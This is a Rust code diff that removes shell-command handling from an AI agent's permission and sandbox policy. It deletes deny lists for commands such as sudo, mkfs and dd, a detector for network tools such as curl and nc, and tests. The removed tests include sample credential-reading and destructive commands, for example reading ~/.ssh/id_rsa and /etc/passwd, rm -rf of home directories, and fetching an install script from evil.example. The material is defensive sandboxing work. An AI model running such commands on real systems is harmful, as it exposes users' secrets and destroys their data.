@@ -173,8 +173,6 @@ pub enum PermissionMatcher {
         actions: Vec<FileAction>,
         glob: String,
     },
-    /// Matches a single parsed shell command segment (e.g. `"cargo test *"`, `"git status"`).
-    Shell { pattern: String },
     /// Matches git operations (`actions` empty = any git action; optional remote/branch glob).
     Git {
         #[serde(default)]
@@ -222,7 +220,6 @@ impl fmt::Display for PermissionMatcher {
                     write!(f, "file({list}: {glob})")
                 }
             }
-            Self::Shell { pattern } => write!(f, "shell({pattern})"),
             Self::Git {
                 actions,
                 target_glob,
@@ -302,9 +299,6 @@ impl PermissionMatcher {
             (Self::File { actions, glob }, ToolInvocation::File { action, path }) => {
                 let action_ok = actions.is_empty() || actions.contains(action);
                 action_ok && path_glob_matches(glob, &normalize_rel_path_for_match(path))
-            }
-            (Self::Shell { pattern }, ToolInvocation::ShellSegment { command, .. }) => {
-                shell_pattern_matches(pattern, command)
             }
             (
                 Self::Git {
@@ -502,7 +496,7 @@ pub struct PermissionApprovalInput {
     pub suggested_rule: Option<PermissionMatcher>,
 }
 
-/// Structured representation of a single tool invocation (or parsed shell segment) to evaluate.
+/// Structured representation of a single tool invocation to evaluate.
 #[derive(Debug, Clone, PartialEq, Eq)]
 pub enum ToolInvocation {
     File {
@@ -512,10 +506,6 @@ pub enum ToolInvocation {
     FileMove {
         from_path: String,
         to_path: String,
-    },
-    ShellSegment {
-        command: String,
-        write_targets: Vec<String>,
     },
     Git {
         action: GitAction,
@@ -575,13 +565,13 @@ pub struct PolicyEvaluation {
 #[derive(Debug, Clone, Copy, Default, PartialEq, Eq, Hash, Serialize, Deserialize)]
 #[serde(rename_all = "snake_case")]
 pub enum TrustProfile {
-    /// Conservative default: prompts on file delete/move, remote git, non-build shell, web, and MCP.
+    /// Conservative default: prompts on file delete/move, remote git, web, and MCP.
     #[default]
     Strict,
-    /// Low-friction local development: auto-allows workspace file delete/move, web search,
-    /// and common local dev shell commands; still prompts on remote git, arbitrary shell, web fetch, and MCP.
+    /// Low-friction local development: auto-allows workspace file delete/move and web search;
+    /// still prompts on remote git, web fetch, and MCP.
     StandardDev,
-    /// High autonomy inside the workspace: auto-allows workspace files, local shell, web, and MCP;
+    /// High autonomy inside the workspace: auto-allows workspace files, web, and MCP;
     /// still prompts on remote git (`push`/`create_pr`) and enforces Hard Safety invariants.
     Trusted,
 }
@@ -668,33 +658,6 @@ impl PermissionPolicy {
                 reason,
                 suggested_rule: None,
             };
-        }
-
-        // For ShellSegment, also evaluate any write-redirection targets as File::Write!
-        if let ToolInvocation::ShellSegment {
-            command,
-            write_targets,
-        } = invocation
-        {
-            let mut result = self.evaluate_single_non_composite(invocation);
-            for target in write_targets {
-                let target_eval = self.evaluate(&ToolInvocation::File {
-                    action: FileAction::Write,
-                    path: target.clone(),
-                });
-                if target_eval.decision > result.decision {
-                    result = PolicyEvaluation {
-                        decision: target_eval.decision,
-                        matched_rule_id: target_eval.matched_rule_id,
-                        reason: format!(
-                            "shell redirection to `{target}` in `{command}`: {}",
-                            target_eval.reason
-                        ),
-                        suggested_rule: target_eval.suggested_rule,
-                    };
-                }
-            }
-            return self.finalize_interactive(result);
         }
 
         let eval = self.evaluate_single_non_composite(invocation);
@@ -812,16 +775,6 @@ impl PermissionPolicy {
                     != PermissionDecision::Deny
             }
             "git" | "git_read" | "git_commit" | "git_remote" => false,
-            "run_shell" => {
-                !matches!(self.preset, PolicyPreset::Subagent { .. })
-                    && self
-                        .evaluate(&ToolInvocation::ShellSegment {
-                            command: "ls".into(),
-                            write_targets: vec![],
-                        })
-                        .decision
-                        != PermissionDecision::Deny
-            }
             "web" => {
                 self.evaluate(&ToolInvocation::Web {
                     action: WebAction::Search,
@@ -898,20 +851,6 @@ pub fn hard_safety_deny(invocation: &ToolInvocation) -> Option<String> {
             "external git operations are disabled by hard sandbox policy; use the `file` tool with action 'diff', 'snapshot', or 'revert' to inspect, checkpoint, or undo edits"
                 .into(),
         ),
-        ToolInvocation::ShellSegment {
-            command,
-            write_targets,
-        } => {
-            if let Some(reason) = hard_denied_shell_segment(command) {
-                return Some(reason);
-            }
-            for target in write_targets {
-                if let Some(reason) = hard_denied_path(target, true) {
-                    return Some(format!("shell write redirection rejected: {reason}"));
-                }
-            }
-            None
-        }
         _ => None,
     }
 }
@@ -952,117 +891,6 @@ pub fn hard_denied_path(raw_path: &str, is_mutating: bool) -> Option<String> {
     None
 }
 
-/// Returns `true` if a shell argument references a path outside the workspace
-/// (absolute path, home dir `~`/`$HOME`, drive prefix, or `..` traversal) or,
-/// when `is_mutating` is `true`, targets `.git`/`.symphony`.
-pub fn shell_arg_escapes_workspace(raw_arg: &str, is_mutating: bool) -> bool {
-    let trimmed = raw_arg.trim().trim_matches(|c| c == '\'' || c == '"');
-    if trimmed.is_empty() || trimmed == "-" || trimmed == "/dev/null" {
-        return false;
-    }
-    let lower = trimmed.to_ascii_lowercase();
-    if lower.starts_with("$home") || lower.starts_with("${home}") {
-        return true;
-    }
-    if hard_denied_path(trimmed, is_mutating).is_some() {
-        return true;
-    }
-    false
-}
-
-/// Checks whether any path-like argument in `args` escapes the workspace.
-/// Inspects both bare positional arguments and `--flag=value` forms.
-fn any_shell_arg_escapes_workspace(args: &[&str], is_mutating: bool) -> bool {
-    for &arg in args {
-        if let Some((_, val)) = arg.strip_prefix("--").and_then(|s| s.split_once('=')) {
-            if shell_arg_escapes_workspace(val, is_mutating) {
-                return true;
-            }
-            continue;
-        }
-        if arg.starts_with('-') {
-            continue;
-        }
-        if shell_arg_escapes_workspace(arg, is_mutating) {
-            return true;
-        }
-    }
-    false
-}
-
-/// Rejects catastrophic privilege-escalation or host-destroying shell commands.
-pub fn hard_denied_shell_segment(command: &str) -> Option<String> {
-    let trimmed = command.trim();
-    if trimmed.is_empty() {
-        return None;
-    }
-    let lower = trimmed.to_ascii_lowercase();
-    let tokens: Vec<&str> = lower.split_whitespace().collect();
-    let first = tokens.first().copied().unwrap_or("");
-
-    // Strip path prefix like `/usr/bin/sudo` -> `sudo`
-    let bin = first.rsplit('/').next().unwrap_or(first);
-
-    if bin == "git" {
-        return Some(
-            "shell command `git` is forbidden by hard sandbox policy; use the `file` tool with action 'diff', 'snapshot', or 'revert' to inspect, checkpoint, or undo workspace edits"
-                .into(),
-        );
-    }
-
-    if matches!(
-        bin,
-        "sudo"
-            | "su"
-            | "doas"
-            | "mkfs"
-            | "shutdown"
-            | "reboot"
-            | "halt"
-            | "poweroff"
-            | "launchctl"
-            | "systemctl"
-            | "diskutil"
-            | "fdisk"
-            | "parted"
-    ) || bin.starts_with("mkfs.")
-    {
-        return Some(format!(
-            "shell command `{bin}` is forbidden by hard sandbox policy"
-        ));
-    }
-
-    if bin == "dd"
-        && tokens
-            .iter()
-            .any(|t| t.starts_with("if=") || t.starts_with("of=/dev/"))
-    {
-        return Some("raw block-device `dd` command is forbidden by hard sandbox policy".into());
-    }
-
-    if bin == "rm" {
-        let raw_tokens: Vec<&str> = trimmed.split_whitespace().collect();
-        let has_recursive = raw_tokens.iter().skip(1).any(|t| {
-            *t == "--recursive"
-                || (t.starts_with('-')
-                    && !t.starts_with("--")
-                    && (t.contains('r') || t.contains('R')))
-        });
-        let targets_outside_workspace = raw_tokens
-            .iter()
-            .skip(1)
-            .any(|t| !t.starts_with('-') && shell_arg_escapes_workspace(t, true));
-        if has_recursive && targets_outside_workspace {
-            return Some(
-                "destructive recursive `rm` targeting a path outside the workspace is forbidden"
-                    .into(),
-            );
-        }
-    }
-
-    None
-}
-
 fn evaluate_preset(
     preset: &PolicyPreset,
     trust_profile: TrustProfile,
@@ -1091,23 +919,6 @@ fn evaluate_plan_preset(invocation: &ToolInvocation) -> PolicyEvaluation {
         )),
         ToolInvocation::Git { .. } => {
             deny("external git operations are disabled by sandbox policy")
-        }
-        ToolInvocation::ShellSegment {
-            command,
-            write_targets,
-        } => {
-            if !write_targets.is_empty() {
-                return deny(format!(
-                    "shell redirection in `{command}` is not permitted in read-only Plan mode"
-                ));
-            }
-            if is_safe_readonly_shell_command(command) {
-                allow("read-only shell inspection allowed in Plan mode")
-            } else {
-                deny(format!(
-                    "shell command `{command}` is not permitted in read-only Plan mode"
-                ))
-            }
         }
         ToolInvocation::Web { .. } => ask(
             "outbound web access requires approval",
@@ -1156,43 +967,6 @@ fn evaluate_agent_preset(
         ToolInvocation::Git { .. } => {
             deny("external git operations are disabled by sandbox policy")
         }
-        ToolInvocation::ShellSegment { command, .. } => match trust_profile {
-            TrustProfile::Strict => {
-                if is_safe_readonly_shell_command(command) || is_safe_build_or_test_command(command)
-                {
-                    allow("read-only or build/test shell command allowed in Agent mode")
-                } else if is_likely_network_shell_command(command) {
-                    ask(
-                        format!("network shell command `{command}` requires user approval"),
-                        suggest_grant_rule(invocation),
-                    )
-                } else {
-                    ask(
-                        format!("shell command `{command}` requires user approval"),
-                        suggest_grant_rule(invocation),
-                    )
-                }
-            }
-            TrustProfile::StandardDev => {
-                if is_safe_readonly_shell_command(command)
-                    || is_safe_build_or_test_command(command)
-                    || is_safe_dev_shell_command(command)
-                {
-                    allow("local dev shell command allowed by Standard Dev trust profile")
-                } else if is_likely_network_shell_command(command) {
-                    ask(
-                        format!("network shell command `{command}` requires user approval"),
-                        suggest_grant_rule(invocation),
-                    )
-                } else {
-                    ask(
-                        format!("shell command `{command}` requires user approval"),
-                        suggest_grant_rule(invocation),
-                    )
-                }
-            }
-            TrustProfile::Trusted => allow("local shell command allowed by Trusted profile"),
-        },
         ToolInvocation::Web { action, .. } => match (trust_profile, action) {
             (TrustProfile::Trusted, _) => allow("web access allowed by Trusted profile"),
             (TrustProfile::StandardDev, WebAction::Search) => {
@@ -1300,16 +1074,6 @@ pub fn suggest_grant_rule(invocation: &ToolInvocation) -> Option<PermissionMatch
             actions: vec![FileAction::Move],
             glob: normalize_rel_path_for_match(from_path),
         }),
-        ToolInvocation::ShellSegment { command, .. } => {
-            let tokens: Vec<&str> = command.split_whitespace().collect();
-            let pattern = match tokens.as_slice() {
-                [] => return None,
-                [bin] => (*bin).to_string(),
-                [bin, sub, ..] if !sub.starts_with('-') => format!("{bin} {sub} *"),
-                [bin, ..] => format!("{bin} *"),
-            };
-            Some(PermissionMatcher::Shell { pattern })
-        }
         ToolInvocation::Git { action, target } => Some(PermissionMatcher::Git {
             actions: vec![*action],
             target_glob: target.clone(),
@@ -1330,302 +1094,6 @@ pub fn suggest_grant_rule(invocation: &ToolInvocation) -> Option<PermissionMatch
             actions: vec![*action],
         }),
         ToolInvocation::Tool { name } => Some(PermissionMatcher::Tool { name: name.clone() }),
-    }
-}
-
-/// Returns `true` if a single parsed shell command segment is a known read-only inspection command
-/// confined to the workspace (no arguments escaping via `/`, `~`, `$HOME`, or `..`).
-pub fn is_safe_readonly_shell_command(command: &str) -> bool {
-    let tokens: Vec<&str> = command.split_whitespace().collect();
-    let Some(first) = tokens.first().copied() else {
-        return false;
-    };
-    let bin = first.rsplit('/').next().unwrap_or(first);
-    let rest = &tokens[1..];
-
-    // Reject `find` with mutating flags (`-exec`, `-execdir`, `-delete`, `-ok`) or out-of-workspace roots.
-    if bin == "find" {
-        if rest
-            .iter()
-            .any(|t| matches!(*t, "-exec" | "-execdir" | "-delete" | "-ok" | "-okdir"))
-        {
-            return false;
-        }
-        return !any_shell_arg_escapes_workspace(rest, false);
-    }
-
-    // Reject `sed -i` (in-place mutation) or file arguments escaping the workspace.
-    if bin == "sed" {
-        if rest
-            .iter()
-            .any(|t| *t == "-i" || t.starts_with("-i") || *t == "--in-place")
-        {
-            return false;
-        }
-        return !sed_or_search_args_escape_workspace(rest, true);
-    }
-
-    // Search commands where the first positional argument is a pattern (unless `-e`/`-f` is used).
-    if matches!(bin, "rg" | "grep" | "egrep" | "fgrep") {
-        return !sed_or_search_args_escape_workspace(rest, false);
-    }
-
-    // Read-only file/directory inspection commands whose positional arguments are paths.
-    if matches!(
-        bin,
-        "ls" | "cat"
-            | "head"
-            | "tail"
-            | "wc"
-            | "fd"
-            | "tree"
-            | "stat"
-            | "file"
-            | "sort"
-            | "uniq"
-            | "cut"
-            | "diff"
-    ) {
-        return !any_shell_arg_escapes_workspace(rest, false);
-    }
-
-    // `jq` takes a filter expression as first positional arg, followed by optional file paths.
-    if bin == "jq" {
-        return !sed_or_search_args_escape_workspace(rest, false);
-    }
-
-    // Pure stdout/metadata utilities that do not read arbitrary filesystem paths.
-    if matches!(
-        bin,
-        "pwd"
-            | "which"
-            | "whereis"
-            | "echo"
-            | "printf"
-            | "uname"
-            | "date"
-            | "tr"
-            | "true"
-            | "false"
-    ) {
-        return true;
-    }
-
-    if matches!(
-        bin,
-        "cargo" | "rustc" | "node" | "npm" | "python3" | "python" | "go" | "swift" | "dotnet"
-    ) {
-        if tokens.get(1).copied() == Some("--version") || tokens.get(1).copied() == Some("-V") {
-            return true;
-        }
-        if bin == "cargo" && tokens.get(1).copied() == Some("metadata") {
-            return true;
-        }
-    }
-
-    false
-}
-
-/// Checks file path arguments for `rg`/`grep`/`sed`/`jq`, skipping the pattern/filter positional
-/// argument while still inspecting `-f`/`--file` values and all subsequent path arguments.
-fn sed_or_search_args_escape_workspace(args: &[&str], is_sed: bool) -> bool {
-    let mut i = 0;
-    let mut saw_explicit_pattern = false;
-    let mut skipped_first_positional = false;
-
-    while i < args.len() {
-        let arg = args[i];
-        if arg == "--" {
-            return any_shell_arg_escapes_workspace(&args[i + 1..], false);
-        }
-        if matches!(arg, "-f" | "--file") {
-            saw_explicit_pattern = true;
-            if let Some(next) = args.get(i + 1) {
-                if shell_arg_escapes_workspace(next, false) {
-                    return true;
-                }
-                i += 2;
-                continue;
-            }
-        }
-        if let Some(val) = arg.strip_prefix("--file=") {
-            saw_explicit_pattern = true;
-            if shell_arg_escapes_workspace(val, false) {
-                return true;
-            }
-            i += 1;
-            continue;
-        }
-        if matches!(arg, "-e" | "--regexp" | "--expression") {
-            saw_explicit_pattern = true;
-            i += 2;
-            continue;
-        }
-        if arg.starts_with("--regexp=") || arg.starts_with("--expression=") {
-            saw_explicit_pattern = true;
-            i += 1;
-            continue;
-        }
-        if !is_sed
-            && matches!(
-                arg,
-                "-g" | "--glob" | "-t" | "--type" | "-m" | "-A" | "-B" | "-C"
-            )
-        {
-            i += 2;
-            continue;
-        }
-        if let Some((_, val)) = arg.strip_prefix("--").and_then(|s| s.split_once('=')) {
-            if shell_arg_escapes_workspace(val, false) {
-                return true;
-            }
-            i += 1;
-            continue;
-        }
-        if arg.starts_with('-') {
-            i += 1;
-            continue;
-        }
-        // First positional argument is the pattern/filter unless `-e`/`-f` was already provided.
-        if !saw_explicit_pattern && !skipped_first_positional {
-            skipped_first_positional = true;
-            i += 1;
-            continue;
-        }
-        if shell_arg_escapes_workspace(arg, false) {
-            return true;
-        }
-        i += 1;
-    }
-    false
-}
-
-/// Returns `true` if a single parsed shell command segment is a standard local build/test/lint command.
-pub fn is_safe_build_or_test_command(command: &str) -> bool {
-    let tokens: Vec<&str> = command.split_whitespace().collect();
-    let Some(first) = tokens.first().copied() else {
-        return false;
-    };
-    let bin = first.rsplit('/').next().unwrap_or(first);
-    let sub = tokens.get(1).copied().unwrap_or("");
-
-    match bin {
-        "cargo" => matches!(
-            sub,
-            "test" | "check" | "clippy" | "build" | "fmt" | "doc" | "bench" | "metadata" | "tree"
-        ),
-        "npm" | "pnpm" | "yarn" | "bun" => {
-            matches!(sub, "test" | "run" | "build" | "lint" | "typecheck")
-        }
-        "npx" => matches!(
-            sub,
-            "tsc" | "eslint" | "prettier" | "vitest" | "jest" | "vite"
-        ),
-        "pytest" | "mypy" | "ruff" | "flake8" | "black" => true,
-        "python" | "python3" => {
-            sub == "-m"
-                && matches!(
-                    tokens.get(2).copied().unwrap_or(""),
-                    "unittest" | "pytest" | "mypy" | "ruff" | "py_compile"
-                )
-        }
-        "go" => matches!(sub, "test" | "vet" | "build" | "fmt"),
-        "swift" => matches!(sub, "test" | "build"),
-        "dotnet" => matches!(sub, "test" | "build"),
-        "gradle" | "gradlew" | "mvn" | "mvnw" => {
-            matches!(sub, "test" | "check" | "build" | "verify" | "compile")
-        }
-        "cmake" | "ctest" | "meson" | "ninja" => true,
-        "make" => matches!(sub, "" | "test" | "check" | "build" | "lint" | "all"),
-        "mise" => sub == "run",
-        _ => false,
-    }
-}
-
-/// Returns `true` if a single parsed shell command segment is likely to make outbound network
-/// requests (HTTP clients, remote shells, package downloads/installs) and should pause for
-/// approval unless explicitly allowed.
-pub fn is_likely_network_shell_command(command: &str) -> bool {
-    let tokens: Vec<&str> = command.split_whitespace().collect();
-    let Some(first) = tokens.first().copied() else {
-        return false;
-    };
-    let bin = first.rsplit('/').next().unwrap_or(first);
-    let sub = tokens.get(1).copied().unwrap_or("");
-
-    if matches!(
-        bin,
-        "curl"
-            | "wget"
-            | "ssh"
-            | "scp"
-            | "sftp"
-            | "rsync"
-            | "nc"
-            | "ncat"
-            | "netcat"
-            | "telnet"
-            | "ftp"
-            | "dig"
-            | "nslookup"
-            | "host"
-            | "ping"
-            | "gh"
-    ) {
-        return true;
-    }
-
-    match bin {
-        "cargo" => matches!(
-            sub,
-            "add" | "update" | "fetch" | "install" | "publish" | "search"
-        ),
-        "npm" | "pnpm" | "yarn" | "bun" => {
-            matches!(
-                sub,
-                "install" | "i" | "ci" | "add" | "update" | "create" | "publish"
-            )
-        }
-        "pip" | "pip3" | "uv" | "poetry" => matches!(sub, "install" | "sync" | "add" | "download"),
-        "go" => {
-            sub == "get"
-                || (sub == "mod"
-                    && matches!(tokens.get(2).copied().unwrap_or(""), "download" | "tidy"))
-        }
-        "mise" => matches!(sub, "install" | "upgrade"),
-        "rustup" => matches!(sub, "update" | "install" | "component" | "target"),
-        "brew" | "apt" | "apt-get" | "dnf" | "pacman" | "apk" => {
-            matches!(sub, "install" | "upgrade" | "update" | "fetch" | "search")
-        }
-        "docker" | "podman" => matches!(sub, "pull" | "push" | "login"),
-        _ => false,
-    }
-}
-
-/// Returns `true` if a single parsed shell command segment is a common local development
-/// command (workspace-confined filesystem manipulation and offline local tool subcommands)
-/// auto-allowed under [`TrustProfile::StandardDev`]. Hard Safety checks run before this function,
-/// and network-hitting package installs/downloads require approval unless explicitly allowed.
-pub fn is_safe_dev_shell_command(command: &str) -> bool {
-    let tokens: Vec<&str> = command.split_whitespace().collect();
-    let Some(first) = tokens.first().copied() else {
-        return false;
-    };
-    let bin = first.rsplit('/').next().unwrap_or(first);
-    let sub = tokens.get(1).copied().unwrap_or("");
-
-    if matches!(bin, "mkdir" | "touch" | "cp" | "mv" | "rm") {
-        return !any_shell_arg_escapes_workspace(&tokens[1..], true);
-    }
-
-    match bin {
-        "cargo" => matches!(sub, "remove" | "run" | "clean"),
-        "npm" | "pnpm" | "yarn" | "bun" => matches!(sub, "remove" | "exec"),
-        "pip" | "pip3" | "uv" | "poetry" => matches!(sub, "remove" | "run" | "venv"),
-        "go" => matches!(sub, "run" | "generate"),
-        "mise" => matches!(sub, "use" | "exec"),
-        "rustup" => sub == "show",
-        _ => false,
     }
 }
 
@@ -1667,28 +1135,6 @@ fn match_path_segments(pat: &[&str], path: &[&str]) -> bool {
         (Some(p), Some(s)) => wildcard_matches(p, s) && match_path_segments(&pat[1..], &path[1..]),
         _ => false,
     }
-}
-
-/// Matches a normalized shell command against a shell pattern.
-/// A trailing ` *` matches both the bare prefix (`"cargo test"`) and any space-separated arguments
-/// (`"cargo test --workspace"`), without matching `"cargo test_extra"`.
-pub fn shell_pattern_matches(pattern: &str, command: &str) -> bool {
-    let pat = pattern.trim();
-    let cmd = command.trim();
-    if pat == "*" || pat == "**" {
-        return true;
-    }
-    if let Some(prefix) = pat.strip_suffix(" *") {
-        let prefix = prefix.trim();
-        if cmd == prefix {
-            return true;
-        }
-        if let Some(rest) = cmd.strip_prefix(prefix) {
-            return rest.starts_with(char::is_whitespace);
-        }
-        return false;
-    }
-    wildcard_matches(pat, cmd)
 }
 
 /// Simple `*` and `?` wildcard matching (no external regex/glob crate required).
@@ -1744,7 +1190,7 @@ mod tests {
     }
 
     #[test]
-    fn glob_and_shell_pattern_matching_handles_edge_cases() {
+    fn glob_pattern_matching_handles_edge_cases() {
         assert!(path_glob_matches("**", "a/b/c.rs"));
         assert!(path_glob_matches("src/**", "src/lib.rs"));
         assert!(path_glob_matches("src/**", "src/nested/deep/mod.rs"));
@@ -1752,28 +1198,10 @@ mod tests {
         assert!(path_glob_matches("**/*.rs", "lib.rs"));
         assert!(path_glob_matches("**/*.rs", "crates/core/src/lib.rs"));
         assert!(!path_glob_matches("src/*.rs", "src/nested/lib.rs"));
-
-        assert!(shell_pattern_matches("cargo test *", "cargo test"));
-        assert!(shell_pattern_matches(
-            "cargo test *",
-            "cargo test --workspace"
-        ));
-        assert!(!shell_pattern_matches("cargo test *", "cargo test_evil"));
-        assert!(shell_pattern_matches(
-            "git push origin/*",
-            "git push origin/main"
-        ));
     }
 
     #[test]
     fn hard_safety_invariants_cannot_be_overridden_by_allow_rules() {
-        let allow_all_shell = make_rule(
-            PermissionScopeLevel::Workspace,
-            PermissionMatcher::Shell {
-                pattern: "*".into(),
-            },
-            PermissionDecision::Allow,
-        );
         let allow_all_files = make_rule(
             PermissionScopeLevel::Workspace,
             PermissionMatcher::File {
@@ -1784,19 +1212,10 @@ mod tests {
         );
         let policy = PermissionPolicy::from_preset(PolicyPreset::Agent).with_rules(
             vec![],
-            vec![allow_all_shell, allow_all_files],
+            vec![allow_all_files],
             vec![],
         );
 
-        assert_eq!(
-            policy
-                .evaluate(&ToolInvocation::ShellSegment {
-                    command: "sudo rm -rf /tmp/foo".into(),
-                    write_targets: vec![],
-                })
-                .decision,
-            PermissionDecision::Deny
-        );
         assert_eq!(
             policy
                 .evaluate(&ToolInvocation::File {
@@ -1827,16 +1246,9 @@ mod tests {
             },
             PermissionDecision::Deny,
         );
-        let allow_curl_docs = make_rule(
-            PermissionScopeLevel::Workspace,
-            PermissionMatcher::Shell {
-                pattern: "curl https://docs.rs/*".into(),
-            },
-            PermissionDecision::Allow,
-        );
         let policy = PermissionPolicy::from_preset(PolicyPreset::Agent).with_rules(
             vec![deny_secrets],
-            vec![allow_curl_docs],
+            vec![],
             vec![],
         );
 
@@ -1849,60 +1261,16 @@ mod tests {
                 .decision,
             PermissionDecision::Deny
         );
-        assert_eq!(
-            policy
-                .evaluate(&ToolInvocation::ShellSegment {
-                    command: "curl https://docs.rs/serde".into(),
-                    write_targets: vec![],
-                })
-                .decision,
-            PermissionDecision::Allow
-        );
-        // Unmatched curl still resolves to Ask with a suggested grant rule.
-        let curl_other = policy.evaluate(&ToolInvocation::ShellSegment {
-            command: "curl https://evil.example/install.sh".into(),
-            write_targets: vec![],
-        });
-        assert_eq!(curl_other.decision, PermissionDecision::Ask);
-        assert!(curl_other.suggested_rule.is_some());
     }
 
     #[test]
-    fn plan_preset_allows_readonly_shell_and_blocks_mutations() {
+    fn plan_preset_blocks_mutations_and_allows_memory() {
         let policy = PermissionPolicy::from_preset(PolicyPreset::Plan);
         assert_eq!(
             policy
-                .evaluate(&ToolInvocation::ShellSegment {
-                    command: "ls -la".into(),
-                    write_targets: vec![],
-                })
-                .decision,
-            PermissionDecision::Allow
-        );
-        // External git commands are hard-denied across all modes, including Plan.
-        assert_eq!(
-            policy
-                .evaluate(&ToolInvocation::ShellSegment {
-                    command: "git status --short".into(),
-                    write_targets: vec![],
-                })
-                .decision,
-            PermissionDecision::Deny
-        );
-        assert_eq!(
-            policy
-                .evaluate(&ToolInvocation::ShellSegment {
-                    command: "cargo test".into(),
-                    write_targets: vec![],
-                })
-                .decision,
-            PermissionDecision::Deny
-        );
-        assert_eq!(
-            policy
-                .evaluate(&ToolInvocation::ShellSegment {
-                    command: "cat Cargo.toml".into(),
-                    write_targets: vec!["out.txt".into()],
+                .evaluate(&ToolInvocation::File {
+                    action: FileAction::Write,
+                    path: "out.txt".into(),
                 })
                 .decision,
             PermissionDecision::Deny
@@ -1966,18 +1334,6 @@ mod tests {
             action: FileAction::Delete,
             path: "src/old.rs".into(),
         };
-        let dev_shell = ToolInvocation::ShellSegment {
-            command: "mkdir -p tmp/out".into(),
-            write_targets: vec![],
-        };
-        let git_shell_status = ToolInvocation::ShellSegment {
-            command: "git status".into(),
-            write_targets: vec![],
-        };
-        let git_shell_commit = ToolInvocation::ShellSegment {
-            command: "git commit -m test".into(),
-            write_targets: vec![],
-        };
         let web_search = ToolInvocation::Web {
             action: WebAction::Search,
             domain: None,
@@ -1994,17 +1350,9 @@ mod tests {
             action: GitAction::Push,
             target: Some("origin".into()),
         };
-        let sudo_cmd = ToolInvocation::ShellSegment {
-            command: "sudo rm -rf /tmp/x".into(),
-            write_targets: vec![],
-        };
 
         // Strict
         assert_eq!(strict.evaluate(&file_del).decision, PermissionDecision::Ask);
-        assert_eq!(
-            strict.evaluate(&dev_shell).decision,
-            PermissionDecision::Ask
-        );
         assert_eq!(
             strict.evaluate(&web_search).decision,
             PermissionDecision::Ask
@@ -2014,10 +1362,6 @@ mod tests {
         // StandardDev
         assert_eq!(
             standard.evaluate(&file_del).decision,
-            PermissionDecision::Allow
-        );
-        assert_eq!(
-            standard.evaluate(&dev_shell).decision,
             PermissionDecision::Allow
         );
         assert_eq!(
@@ -2033,26 +1377,10 @@ mod tests {
             standard.evaluate(&git_push).decision,
             PermissionDecision::Deny
         );
-        assert_eq!(
-            standard.evaluate(&git_shell_status).decision,
-            PermissionDecision::Deny
-        );
-        assert_eq!(
-            standard.evaluate(&git_shell_commit).decision,
-            PermissionDecision::Deny
-        );
-        assert_eq!(
-            standard.evaluate(&sudo_cmd).decision,
-            PermissionDecision::Deny
-        );
 
         // Trusted
         assert_eq!(
             trusted.evaluate(&file_del).decision,
-            PermissionDecision::Allow
-        );
-        assert_eq!(
-            trusted.evaluate(&dev_shell).decision,
             PermissionDecision::Allow
         );
         assert_eq!(
@@ -2063,19 +1391,6 @@ mod tests {
         // External git is hard-denied even in Trusted
         assert_eq!(
             trusted.evaluate(&git_push).decision,
-            PermissionDecision::Deny
-        );
-        assert_eq!(
-            trusted.evaluate(&git_shell_status).decision,
-            PermissionDecision::Deny
-        );
-        assert_eq!(
-            trusted.evaluate(&git_shell_commit).decision,
-            PermissionDecision::Deny
-        );
-        // Hard safety still denies
-        assert_eq!(
-            trusted.evaluate(&sudo_cmd).decision,
             PermissionDecision::Deny
         );
 
@@ -2108,147 +1423,6 @@ mod tests {
         assert_eq!(
             trusted_with_deny.evaluate(&file_del).decision,
             PermissionDecision::Deny
-        );
-    }
-
-    #[test]
-    fn shell_argument_path_escapes_and_network_commands_are_gated() {
-        let plan = PermissionPolicy::from_preset(PolicyPreset::Plan);
-        let strict = PermissionPolicy::from_preset(PolicyPreset::Agent);
-        let standard = PermissionPolicy::from_preset(PolicyPreset::Agent)
-            .with_trust_profile(TrustProfile::StandardDev);
-
-        // Read-only commands targeting outside the workspace must NOT auto-allow.
-        for cmd in [
-            "cat ~/.ssh/id_rsa",
-            "cat /etc/passwd",
-            "ls ../sibling",
-            "rg secret ~/.aws",
-            "rg -f /etc/hosts foo src/",
-            "find / -name id_rsa",
-            "sed 's/a/b/' /etc/passwd",
-            "head -n 5 $HOME/.netrc",
-        ] {
-            let inv = ToolInvocation::ShellSegment {
-                command: cmd.into(),
-                write_targets: vec![],
-            };
-            assert_eq!(
-                plan.evaluate(&inv).decision,
-                PermissionDecision::Deny,
-                "Plan mode must deny `{cmd}`"
-            );
-            assert_eq!(
-                strict.evaluate(&inv).decision,
-                PermissionDecision::Ask,
-                "Strict mode must ask for `{cmd}`"
-            );
-            assert_eq!(
-                standard.evaluate(&inv).decision,
-                PermissionDecision::Ask,
-                "StandardDev mode must ask for `{cmd}`"
-            );
-        }
-
-        // Workspace-confined read-only commands still auto-allow (including patterns with `/`).
-        for cmd in [
-            "cat src/lib.rs",
-            "rg /api/v1 src/",
-            "sed /foo/d src/lib.rs",
-            "find src -name *.rs",
-            "ls -la crates/",
-        ] {
-            let inv = ToolInvocation::ShellSegment {
-                command: cmd.into(),
-                write_targets: vec![],
-            };
-            assert_eq!(
-                plan.evaluate(&inv).decision,
-                PermissionDecision::Allow,
-                "Plan mode should allow workspace-confined `{cmd}`"
-            );
-        }
-
-        // Recursive `rm` targeting any path outside the workspace is hard-denied.
-        for cmd in [
-            "rm -rf ~/Documents",
-            "rm -rf /Users/alice/Desktop",
-            "rm -rf $HOME/projects",
-            "rm -rf ../other-repo",
-            "rm -rf .git",
-        ] {
-            let inv = ToolInvocation::ShellSegment {
-                command: cmd.into(),
-                write_targets: vec![],
-            };
-            assert_eq!(
-                standard.evaluate(&inv).decision,
-                PermissionDecision::Deny,
-                "Hard safety must deny `{cmd}`"
-            );
-        }
-
-        // Non-recursive dev file commands escaping workspace escalate to Ask in StandardDev.
-        for cmd in [
-            "cp src/a.rs /tmp/a.rs",
-            "mv src/a.rs ../a.rs",
-            "touch .git/x",
-        ] {
-            let inv = ToolInvocation::ShellSegment {
-                command: cmd.into(),
-                write_targets: vec![],
-            };
-            assert_eq!(
-                standard.evaluate(&inv).decision,
-                PermissionDecision::Ask,
-                "StandardDev must ask for `{cmd}`"
-            );
-        }
-
-        // Network-hitting package installs and HTTP tools must pause and ask unless explicitly allowed.
-        for cmd in [
-            "curl https://example.com",
-            "cargo add serde",
-            "cargo fetch",
-            "npm install lodash",
-            "pip install requests",
-            "go get example.com/mod",
-            "mise install",
-        ] {
-            let inv = ToolInvocation::ShellSegment {
-                command: cmd.into(),
-                write_targets: vec![],
-            };
-            let eval = standard.evaluate(&inv);
-            assert_eq!(
-                eval.decision,
-                PermissionDecision::Ask,
-                "StandardDev must ask for network command `{cmd}`"
-            );
-            assert!(
-                eval.reason.contains("network"),
